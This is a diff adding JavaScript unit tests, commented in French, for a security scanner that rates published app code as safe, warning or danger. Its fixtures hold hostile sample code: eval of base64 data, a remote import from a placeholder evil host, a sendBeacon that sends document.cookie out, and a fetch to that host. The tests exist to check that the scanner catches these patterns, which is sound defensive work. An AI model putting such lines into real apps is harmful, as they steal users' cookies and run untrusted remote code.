@@ -968,3 +968,63 @@ test('publisher v2 : changelog persisté, bumpDownload, export/import .alizapp.j
   assert.throws(() => publisher.importAppPackage(root2, JSON.stringify({ format: 'zip' })), /alizapp/);
   assert.throws(() => publisher.importAppPackage(root2, JSON.stringify({ format: 'alizapp', name: 'x', code: 'rien' })), /invalide/);
 });
+
+// ---- v1.10.0 : scan de sécurité des apps publiées ----
+import * as security from '../src/core/security.js';
+
+test('security : scanAppCode — propre/dangereux/avertissement, scores, lignes, sanitize', () => {
+  const clean = security.scanAppCode('export function mount(body, winCtx) { body.innerHTML = "<p>ok</p>"; }');
+  assert.equal(clean.level, 'safe');
+  assert.ok(clean.score >= 90);
+  assert.equal(clean.totalFindings, 0);
+
+  const evil = 'export function mount(b, w) {\n  eval(atob("YWxlcnQ="));\n  import("https://evil.example/m.js");\n  navigator.sendBeacon("https://x", document.cookie);\n}';
+  const s = security.scanAppCode(evil);
+  assert.equal(s.level, 'danger');
+  assert.ok(s.score < 50, 'score < 50 pour eval+import externe+sendBeacon+cookie');
+  const rules = s.findings.map((f) => f.rule);
+  assert.ok(rules.includes('eval') && rules.includes('dyn-import') && rules.includes('sendbeacon') && rules.includes('cookie'));
+  assert.ok(s.findings.find((f) => f.rule === 'eval').line === 2, 'n° de ligne correct');
+
+  const warn = security.scanAppCode('export function mount(b, w) { document.cookie; location.href = "https://x"; } // http://a');
+  assert.equal(warn.level, 'warning');
+  assert.ok(warn.score >= 50 && warn.score < 80);
+
+  // obfuscation : ligne interminable
+  const obf = security.scanAppCode('export function mount(){} // ' + 'a'.repeat(2000));
+  assert.ok(obf.findings.some((f) => f.rule === 'long-line'), 'ligne longue détectée');
+
+  // sanitizeScan
+  assert.equal(security.sanitizeScan(null), null);
+  const sc = security.sanitizeScan({ score: 250, level: 'bidon', at: '2026-12-03', findings: 3 });
+  assert.equal(sc.score, 100);
+  assert.equal(sc.level, 'safe', 'niveau recalculé depuis le score si invalide');
+  assert.equal(sc.findings, 3);
+  assert.equal(security.levelLabel('safe'), '🛡️ Sans danger');
+  assert.equal(security.levelClass('danger'), 'sec-danger');
+});
+
+test('publisher+security : le scan est persisté à la publication et à l’import de paquet', () => {
+  const root = createRoot();
+  const code = 'export function mount(body, winCtx) { body.textContent = "ok"; }';
+  const app = publisher.publishApp(root, { name: 'App Sécurisée', code });
+  assert.ok(app.scan, 'scan présent à la publication');
+  assert.equal(app.scan.level, 'safe');
+  assert.equal(publisher.findPublished(root, app.id).scan.score, app.scan.score, 'scan persisté dans le VFS');
+  // le catalogue fusionné propage le scan
+  const def = publisher.allApps(root, APPS2).find((a) => a.id === app.id);
+  assert.equal(def.scan.level, 'safe');
+  // metaFor expose security (publiée = scan, officielle = auditées)
+  const metaPub = storeMeta.metaFor(app.id, publisher.allApps(root, APPS2));
+  assert.equal(metaPub.security.official, false);
+  assert.equal(metaPub.security.level, 'safe');
+  const metaOff = storeMeta.metaFor('store', APPS2);
+  assert.equal(metaOff.security.official, true);
+  assert.equal(metaOff.security.score, 100);
+  // import d'un paquet dangereux -> scan danger attaché
+  const evilPkg = JSON.stringify({ format: 'alizapp', name: 'Evil', code: 'export function mount(b,w){ eval("x".repeat(40)); fetch("http://evil.example"); }' });
+  const root2 = createRoot();
+  const imp = publisher.importAppPackage(root2, evilPkg, 'Zoé');
+  assert.equal(imp.scan.level, 'danger');
+  assert.ok(imp.scan.score < 50);
+});
